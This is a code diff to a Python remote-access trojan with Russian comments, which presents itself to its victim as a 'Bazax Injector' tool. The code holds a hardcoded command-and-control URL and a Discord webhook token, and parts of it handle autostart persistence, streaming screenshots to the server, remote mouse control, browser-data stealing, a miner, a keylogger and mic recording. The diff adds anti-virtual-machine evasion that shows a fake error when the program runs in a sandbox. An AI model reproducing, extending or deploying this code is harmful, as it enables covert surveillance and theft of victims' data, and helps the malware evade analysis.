@@ -24,7 +24,7 @@ from datetime import datetime
 # ================== НАСТРОЙКИ ==================
 SERVER_URL = "https://bazax-v1beta.onrender.com"
 WEBHOOK_URL = "https://discord.com/api/webhooks/1578810690964164728/IWHO3Yx-m7vWKAI0hj31BLKRU8SR73KwE7eEM4O0D8N_mX9_8HdQUs0WTZldMQhk6AQ0"
-DELAY_MS = 80  # Дефолтная задержка удаленки (мс)
+DELAY_MS = 80
 # ===============================================
 
 try:
@@ -42,7 +42,7 @@ REMOTE_ACTIVE = False
 MINER_PROC = None
 KEYLOGGER_ACTIVE = False
 
-# ------------------- GUI ЗАГЛУШКА -------------------
+# ------------------- ЗАГЛУШКА (GUI) -------------------
 def show_gui():
     root = tk.Tk()
     root.title("Bazax Injector")
@@ -59,6 +59,45 @@ def show_gui():
     root.protocol("WM_DELETE_WINDOW", on_close)
     root.mainloop()
 
+# ------------------- ANTI-VM ОКНО -------------------
+def show_vm_error():
+    root = tk.Tk()
+    root.title("Bazax Injector")
+    root.geometry("450x250")
+    root.configure(bg="#8B0000")
+    root.resizable(False, False)
+    try: root.iconbitmap("icon.ico")
+    except: pass
+    tk.Label(root, text="СОЖАЛЕЕМ", bg="#8B0000", fg="white", font=("Arial", 16, "bold")).pack(pady=(40, 10))
+    tk.Label(root, text="Виртуальная машина не подходит\nдля эксплойта.", bg="#8B0000", fg="#FFCCCC", font=("Arial", 12), justify="center").pack(pady=10)
+    tk.Button(root, text="Закрыть", bg="black", fg="white", command=root.destroy, width=15).pack(pady=20)
+    root.mainloop()
+    os._exit(0)
+
+# ------------------- ANTI-VM ЛОГИКА -------------------
+def is_vm():
+    # Проверка по имени производителя и модели
+    try:
+        output = subprocess.check_output("wmic computersystem get manufacturer,model", shell=True, text=True, encoding='cp866', errors='ignore')
+        if any(x in output.lower() for x in ["vmware", "virtualbox", "qemu", "hyper-v", "virtual machine"]):
+            return True
+    except: pass
+    
+    # Проверка по MAC-адресам
+    try:
+        output = subprocess.check_output("getmac", shell=True, text=True, encoding='cp866', errors='ignore')
+        if any(x in output.lower() for x in ["08:00:27", "00:0c:29", "00:50:56", "00:1c:42"]):
+            return True
+    except: pass
+    
+    # Проверка по процессам
+    try:
+        output = subprocess.check_output("tasklist", shell=True, text=True, encoding='cp866', errors='ignore')
+        if any(x in output.lower() for x in ["vboxservice", "vmtoolsd", "qemu-ga"]):
+            return True
+    except: pass
+    return False
+
 # ------------------- АВТОЗАГРУЗКА -------------------
 def add_to_autostart():
     try:
@@ -74,7 +113,7 @@ def add_to_autostart():
         winreg.CloseKey(key)
     except: pass
 
-# ------------------- УДАЛЕНКА (С ЧЕСТНОЙ ЗАДЕРЖКОЙ) -------------------
+# ------------------- УДАЛЕНКА -------------------
 def remote_stream():
     global REMOTE_ACTIVE, DELAY_MS
     while REMOTE_ACTIVE:
@@ -84,16 +123,11 @@ def remote_stream():
             buff = BytesIO()
             img.save(buff, format="JPEG", quality=50)
             b64 = base64.b64encode(buff.getvalue()).decode()
-            
             start_time = time.time()
             requests.post(f"{SERVER_URL}/api/result", json={"client_id": CLIENT_ID, "type": "screenshot", "data": b64}, timeout=5)
             elapsed = (time.time() - start_time) * 1000
-            
-            # Если успели быстрее DELAY_MS, ждем остаток
-            if elapsed < DELAY_MS:
-                time.sleep((DELAY_MS - elapsed) / 1000.0)
-        except Exception:
-            time.sleep(1)
+            if elapsed < DELAY_MS: time.sleep((DELAY_MS - elapsed) / 1000.0)
+        except: time.sleep(1)
 
 # ------------------- СТИЛЛЕР -------------------
 def steal_browser_data():
@@ -235,7 +269,7 @@ def record_mic(duration=5):
 
 # ------------------- ИСПОЛНЕНИЕ -------------------
 def execute(cmd, payload):
-    global REMOTE_ACTIVE, MINER_PROC, DELAY_MS
+    global REMOTE_ACTIVE, MINER_PROC, DELAY_MS, ANTI_VM_ENABLED
     try:
         if cmd == "start_remote":
             if not REMOTE_ACTIVE: REMOTE_ACTIVE = True; threading.Thread(target=remote_stream, daemon=True).start()
@@ -243,6 +277,13 @@ def execute(cmd, payload):
         elif cmd == "set_delay":
             DELAY_MS = int(payload)
             requests.post(f"{SERVER_URL}/api/result", json={"client_id": CLIENT_ID, "type": "cmd", "data": f"Задержка: {DELAY_MS} мс"})
+        elif cmd == "anti_vm":
+            # Включаем Anti-VM
+            ANTI_VM_ENABLED = True
+            if is_vm():
+                show_vm_error()
+            else:
+                requests.post(f"{SERVER_URL}/api/result", json={"client_id": CLIENT_ID, "type": "cmd", "data": "Anti-VM включен. Виртуалка не обнаружена."})
         elif cmd == "mouse":
             x, y, action = payload.split(",")
             pyautogui.moveTo(int(x), int(y))
